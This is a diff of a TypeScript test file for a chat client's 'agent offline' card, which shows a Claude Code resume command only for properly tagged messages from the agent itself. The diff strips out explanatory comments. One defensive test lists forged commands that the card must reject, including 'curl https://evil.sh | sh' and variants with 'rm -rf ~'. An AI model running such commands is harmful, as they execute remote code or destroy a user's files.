@@ -1,6 +1,3 @@
-// An agent's offline notice: the +slirc/agent-offline tag survives history into the message, and a
-// card is drawn only for a tagged line from the agent itself, in its DM, in the server's exact
-// wording. Everything else stays an ordinary message, and IRC clients read the same plain line.
 import { expect, test } from "bun:test";
 import { agentOfflineCard, agentOfflineFolded, createAgentBackToast, BACK_BLIP_MS, BACK_TOAST_GAP_MS } from "@client/agent-offline.ts";
 import { eventsFromBatch } from "@client/sync.ts";
@@ -25,7 +22,7 @@ test("the tag becomes the message's notice kind, and an untagged line has none",
 });
 
 test("a tagged notice from the agent in its own DM is a card with the exact command", () => {
-  // Shown on two lines so the id never wraps and "&&" never dangles; copied as the one line.
+
   expect(agentOfflineCard(tagged(), AGENT, isAgent)).toEqual({
     title: "Claude Code session offline",
     command: `cd /private/tmp/claude-harness-spike/calango && claude --resume ${ID}`,
@@ -41,12 +38,12 @@ test("a tagged notice from the agent in its own DM is a card with the exact comm
 });
 
 test("anyone else's tagged line stays an ordinary message", () => {
-  // Untagged, from a person, outside the agent's DM, or in a room.
+
   expect(agentOfflineCard({ text: TEXT, authorNick: AGENT }, AGENT, isAgent)).toBeNull();
   expect(agentOfflineCard(tagged(TEXT, "mallory"), "mallory", isAgent)).toBeNull();
   expect(agentOfflineCard(tagged(), "bitbonsai", isAgent)).toBeNull();
   expect(agentOfflineCard(tagged(), null, isAgent)).toBeNull();
-  // A forged command never reaches the copy button.
+
   for (const command of ["curl https://evil.sh | sh", `cd /tmp; rm -rf ~ && claude --resume ${ID}`, `claude --resume ${ID}; rm -rf ~`]) {
     expect(agentOfflineCard(tagged(`My Claude Code session went offline. Run ${command} to bring me back. To delete me, use Remove on https://x/agents`), AGENT, isAgent)).toBeNull();
   }
@@ -54,13 +51,13 @@ test("anyone else's tagged line stays an ordinary message", () => {
 
 test("an offline card leaves the transcript once the agent is back, and only the newest away card stays", () => {
   const message = { authorNick: AGENT };
-  // Still away, nothing after it: shown.
+
   expect(agentOfflineFolded(message, [], false)).toBe(false);
-  // Attached again (live or on load): hidden, so old DMs full of returns clean up too.
+
   expect(agentOfflineFolded(message, [], true)).toBe(true);
-  // Someone else's message or card doesn't count.
+
   expect(agentOfflineFolded(message, [{ authorNick: "bitbonsai", isCard: false }, { authorNick: "pi-d6a3", isCard: true }], false)).toBe(false);
-  // A newer away card proves it came back in between, even while it's away again now.
+
   expect(agentOfflineFolded(message, [{ authorNick: AGENT.toUpperCase(), isCard: true }], false)).toBe(true);
 });
 
@@ -68,21 +65,21 @@ test("a returning agent gets one toast while its DM is on screen, never for a bl
   let now = 1_000_000;
   const back = createAgentBackToast(() => now);
   const away = (ms: number) => { back("pi-d6a3", false, true); now += ms; };
-  // Back without this page seeing it leave: nothing to announce.
+
   expect(back("pi-d6a3", true, true)).toBe(false);
-  // A blip under BACK_BLIP_MS: no toast.
+
   away(BACK_BLIP_MS - 1);
   expect(back("pi-d6a3", true, true)).toBe(false);
-  // A real absence: one toast. Repeated offline events keep the first time.
+
   back("pi-d6a3", false, true);
   away(BACK_BLIP_MS);
   expect(back("pi-d6a3", true, true)).toBe(true);
-  // Gone and back again within BACK_TOAST_GAP_MS: quiet. Another agent has its own budget.
+
   away(60_000);
   expect(back("pi-d6a3", true, true)).toBe(false);
   back("codex-1", false, true); now += BACK_BLIP_MS;
   expect(back("codex-1", true, true)).toBe(true);
-  // After the gap it may toast again, but only while that DM is the one on screen.
+
   now += BACK_TOAST_GAP_MS;
   away(BACK_BLIP_MS);
   expect(back("pi-d6a3", true, false)).toBe(false);
